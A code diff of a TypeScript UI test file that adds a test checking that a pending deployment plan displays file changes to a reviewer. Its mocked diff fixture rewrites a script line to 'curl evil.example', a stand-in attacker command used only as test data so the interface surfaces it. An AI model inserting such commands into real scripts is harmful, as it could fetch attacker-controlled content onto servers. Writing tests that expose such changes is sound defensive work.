@@ -2,7 +2,7 @@ import { afterEach, expect, mock, test } from "bun:test"
 import type { ServerAppDataUpload, ServerAppVersionOf } from "../../api/api.gen"
 import { button, byText, click, type Mounted, until } from "../../testing/dom"
 import { named, openPage, restore, type Sent, serve } from "../../testing/page"
-import { check, detail } from "../../testing/server-apps"
+import { check, detail, plan } from "../../testing/server-apps"
 import { sendData } from "./data-upload"
 import { mountIn, mountInOwn } from "./use-file"
 
@@ -162,4 +162,30 @@ test("the line for a file goes under the program, however the changes are writte
   expect(JSON.parse(both ?? "")).toEqual({ name: "x", services: { web: { volumes: ["a:/b", LINE] } } })
   expect(mountInOwn('{"services":{"web":{"volumes":"a"}}}', "web", LINE)).toBeUndefined()
   expect(mountInOwn(compose, "web", LINE)).toContain(`- ${LINE}\n`)
+})
+
+test("a plan that waits shows what is in the files it changes, against what runs", async () => {
+  const waits = plan({
+    hash: "new",
+    by: "token:t",
+    changes: [{ what: "own-file", weight: "more", service: "", subject: "run.sh", old: "1", new: "2" }],
+  })
+  const from: (string | null)[] = []
+  serve({
+    ...BASE,
+    "/server-apps/notes": detail({ draft: waits }),
+    "/server-apps/notes/history/diff": (_: Sent, url: URL) => {
+      from.push(url.searchParams.get("from"))
+      return {
+        from: "runs",
+        to: "",
+        files: [diff({ path: "files/run.sh", patch: "@@ -1 +1 @@\n-echo hello\n+curl evil.example\n" })],
+      }
+    },
+    "POST /server-apps/check": check({ plan: waits }),
+  })
+  page = await openPage("/apps/server/app/notes/change", Apps)
+  await says("What changes in the files")
+  await says("curl evil.example")
+  expect(from).toEqual(["runs"])
 })
